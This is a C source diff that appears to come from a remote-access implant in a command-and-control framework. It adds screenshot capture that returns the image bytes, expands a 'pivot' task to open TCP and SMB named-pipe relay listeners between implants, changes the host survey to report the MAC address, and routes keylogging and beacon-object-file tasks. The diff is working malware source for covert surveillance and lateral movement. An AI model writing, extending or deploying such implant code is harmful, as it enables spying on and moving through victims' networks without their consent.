+        int have_tmp = 0;
+        if (api.GetTempPathW(sizeof(temp_dir) / sizeof(temp_dir[0]),
+                             temp_dir) &&
+            api.GetTempFileNameW(temp_dir, L"gde", 0, tmp_w)) {
+            have_tmp = 1;
+        }
+        char tmp[MAX_PATH];
+        int tmp_ok = 0;
+        if (have_tmp) {
+            int tn = api.WideCharToMultiByte(CP_ACP, 0, tmp_w, -1, tmp,
+                                             sizeof(tmp), NULL, NULL);
+            tmp_ok = tn > 0;
+        }
+        if (tmp_ok) {
+            /* PNG ignores encoder params; JPEG takes the quality one. */
+            if (p_save(image, tmp_w, encoder, png ? NULL : &ep) == 0) {
+                size_t len = 0;
+                char *blob = read_whole_file(tmp, &len);
+                if (blob && len > 0 && len <= IMPLANT_MAX_FILE) {
+                    out->data = blob;         /* raw PNG/JPEG bytes */
+                    out->data_len = len;
+                    out->exit_code = 0;
+                    char summary[128];
+                    snprintf(summary, sizeof(summary),
+                             "%dx%d %s, %lu bytes", width, height,
+                             png ? "png" : "jpeg", (unsigned long)len);
+                    summary[sizeof(summary) - 1] = '\0';
+                    out->stdout_str = xstrdup(summary);
+                } else {
+                    xfree(blob);
                 }
-                api.DeleteFileA(tmp);
             }
+            api.DeleteFileA(tmp);
         }
     }
 
@@ -2760,29 +3084,171 @@ static void do_keylog(const wire_task *task, size_t count, task_result *out)
 /* ------------------------------------------------------------------ */
 
 /* The pivot task starts the beacon->beacon relay listener (pivot.c). The
- * port rides TK_PID (task->pid, the keylog-reuses-slots precedent) and the
- * bind address TK_PATH (absent -> pivot_start's default, 127.0.0.1). */
-static void do_pivot(const wire_task *task, task_result *out)
+ * legacy encoding is port=TK_PID and bind=TK_PATH. Typed tasks may instead
+ * carry type in TK_PATH or TK_ARG, with bind/pipe in the other string slot;
+ * accepting both keeps old payloads and new servers wire-compatible. */
+static int pv_string_is(const char *s, const char *want)
 {
-    if (!task->pid || task->pid > 65535) {
+    return s && strcmp(s, want) == 0;
+}
+
+static void do_pivot(const wire_task *task, size_t count, task_result *out)
+{
+    (void)count; /* wire_args_list currently exposes the parsed list directly */
+    const char *type = NULL;
+    const char *endpoint = NULL;
+    const char *pending_key = NULL;
+    int allow_all = 0;
+    int allow_seen = 0;
+    int pending_allow = 0;
+
+    const wire_str *args = wire_args_list(task, count);
+    int args_have_type = 0;
+    for (size_t i = 0; args && i < task->count; i++) {
+        if (pv_string_is(args[i].data, "tcp") ||
+            pv_string_is(args[i].data, "smb")) {
+            args_have_type = 1;
+            break;
+        }
+    }
+    if (args_have_type) {
+        /* Current servers put the selector in TK_ARG and the endpoint in
+         * TK_PATH. The endpoint may itself be named "tcp" or "smb". */
+        if (task->path.data && *task->path.data) {
+            endpoint = task->path.data;
+        }
+    } else if ((pv_string_is(task->path.data, "tcp") ||
+                pv_string_is(task->path.data, "smb")) &&
+               !task->pid && !(task->flags & PIVOT_SMB)) {
+        /* Alternative typed encoding: selector in the primary string. */
+        type = task->path.data;
+    } else if (task->path.data && *task->path.data) {
+        endpoint = task->path.data;
+    }
+
+    for (size_t i = 0; args && i < task->count; i++) {
+        const char *s = args[i].data;
+        if (!s || !*s) {
+            continue;
+        }
+        if (pending_allow) {
+            if (pv_string_is(s, "true") || pv_string_is(s, "1") ||
+                pv_string_is(s, "false") || pv_string_is(s, "0")) {
+                allow_all = pv_string_is(s, "true") || pv_string_is(s, "1");
+                allow_seen = 1;
+                pending_allow = 0;
+                continue;
+            }
+            pending_allow = 0; /* a bare allow_all flag, then the pipe value */
+        }
+        if (pending_key) {
+            endpoint = s;
+            pending_key = NULL;
+            continue;
+        }
+        if (pv_string_is(s, "tcp") || pv_string_is(s, "smb")) {
+            type = s;
+        } else if (pv_string_is(s, "bind") || pv_string_is(s, "pipe")) {
+            pending_key = s;
+        } else if (pv_string_is(s, "allow_all") ||
+                   pv_string_is(s, "--allow-all")) {
+            allow_all = 1;
+            allow_seen = 1;
+            pending_allow = 1;
+        } else if (endpoint &&
+                   (pv_string_is(s, "true") || pv_string_is(s, "1") ||
+                    pv_string_is(s, "false") || pv_string_is(s, "0"))) {
+            allow_all = pv_string_is(s, "true") || pv_string_is(s, "1");
+            allow_seen = 1;
+        } else if (!endpoint) {
+            endpoint = s;
+        }
+    }
+
+    /* A few servers use flag bits rather than another string slot. The high
+     * bits are disjoint from the existing upload flags; the small values are
+     * accepted only for pivot, where those bits have no other meaning. */
+    if ((task->flags & 0x80000000u) || (task->flags & PIVOT_SMB)) {
+        type = "smb";
+    } else if ((task->flags & 0x40000000u) && !type) {
+        type = "tcp";
+    }
+    if ((task->flags & 0x40000000u) || (task->flags & PIVOT_ALLOW_ALL)) {
+        allow_all = 1;
+        allow_seen = 1;
+    }
+    if (!type) {
+        /* A UNC/bare pipe endpoint is unambiguous enough to select SMB;
+         * otherwise retain the original TCP task behavior. */
+        type = endpoint && (strchr(endpoint, '\\') || strchr(endpoint, '/'))
+                   ? "smb"
+                   : "tcp";
+    }
+
+    if (strcmp(type, "smb") == 0 && !allow_seen) {
+        /* SMB has no port or timing fields, so permissive encoders may reuse
+         * one scalar slot for this Boolean. */
+        if (task->pid == 1 || task->seconds == 1 || task->jitter == 1 ||
+            task->quality == 1 ||
+            (task->data_len == 1 && task->data &&
+             *(const uint8_t *)task->data)) {
+            allow_all = 1;
+        }
+    }
+
+    if (strcmp(type, "smb") == 0) {
+        if (!endpoint || !*endpoint) {
+            result_fail(out, "pivot SMB requires a pipe name");
+            return;
+        }
+        int rc = pivot_start_smb(endpoint, allow_all);
+        if (rc == 1) {
+            out->exit_code = 0;
+            char msg[320];
+            pic_snprintf(msg, sizeof(msg),
+                         "pivot SMB listener already active on %s", endpoint);
+            out->stdout_str = xstrdup(msg);
+            return;
+        }
+        if (rc != 0) {
+            result_fail(out, "pivot SMB listener failed for pipe %s", endpoint);
+            return;
+        }
+        out->exit_code = 0;
+        char msg[360];
+        pic_snprintf(msg, sizeof(msg),
+                     "pivot SMB listener active on %s (point an smb-transport "
+                     "implant at it)", endpoint);
+        out->stdout_str = xstrdup(msg);
+        return;
+    }
+    if (strcmp(type, "tcp") != 0) {
+        result_fail(out, "pivot requires type 'tcp' or 'smb'");
+        return;
+    }
+
+    uint32_t port = task->pid;
+    if (!port) {
+        /* Optional compatibility with typed encoders that use another
+         * scalar slot for the port; legacy tasks always use TK_PID. */
+        port = task->seconds ? task->seconds : task->quality;
+    }
+    if (!port || port > 65535) {
         result_fail(out, "pivot requires a port (1-65535)");
         return;
     }
-    const char *bind = task->path.data;
-    int rc = pivot_start(task->pid, bind && *bind ? bind : NULL);
+    int rc = pivot_start(port, endpoint);
     if (rc == 1) {
-        /* already listening on this port: report it, no restart */
         out->exit_code = 0;
         char msg[96];
         pic_snprintf(msg, sizeof(msg), "pivot listener already active on "
-                                       "port %u",
-                     (unsigned)task->pid);
+                                       "port %u", (unsigned)port);
         out->stdout_str = xstrdup(msg);
         return;
     }
     if (rc != 0) {
         result_fail(out, "pivot listener failed (bind/listen on port %u)",
-                    (unsigned)task->pid);
+                    (unsigned)port);
         return;
     }
     out->exit_code = 0;
@@ -2790,8 +3256,8 @@ static void do_pivot(const wire_task *task, task_result *out)
     pic_snprintf(msg, sizeof(msg),
                  "pivot listener active on %s:%u (point a tcp-transport "
                  "implant at it)",
-                 bind && *bind ? bind : PIVOT_DEFAULT_BIND,
-                 (unsigned)task->pid);
+                 endpoint && *endpoint ? endpoint : PIVOT_DEFAULT_BIND,
+                 (unsigned)port);
     out->stdout_str = xstrdup(msg);
 }
 
@@ -2826,7 +3292,13 @@ static void get_os_string(strbuf *sb)
                vi.dwMinorVersion, vi.dwBuildNumber);
 }
 
-static void get_primary_ip(strbuf *sb)
+/*
+ * The primary adapter's HARDWARE address (IP_ADAPTER_INFO.Address, dotted
+ * decimal) - labelled "mac:" by the caller (it used to ride the "ip:"
+ * label, handing operators a hardware address where an IP was expected;
+ * a real address resolution needs more API surface than it is worth).
+ */
+static void get_primary_mac(strbuf *sb)
 {
     if (!api.GetAdaptersInfo) { /* iphlpapi: optional, absent on stripped hosts */
         sb_appendf(sb, "?");
@@ -3006,8 +3478,8 @@ int sysinfo_summary(strbuf *sb, strbuf *blob)
                            : "other";
     sb_appendf(sb, "arch:   %s\n", arch);
 
-    sb_appendf(sb, "ip:     ");
-    get_primary_ip(sb);
+    sb_appendf(sb, "mac:    ");
+    get_primary_mac(sb);
     sb_appendf(sb, "\n");
 
     ULONGLONG uptime_ms = api.GetTickCount64();
@@ -3147,7 +3619,7 @@ static int task_execute_impl(const wire_task *task, size_t count,
         do_keylog(task, count, out);
         return 0;
     case WIRE_TASK_PIVOT:
-        do_pivot(task, out);
+        do_pivot(task, count, out);
         return 0;
     case WIRE_TASK_BOF:
         do_bof(task, count, out);
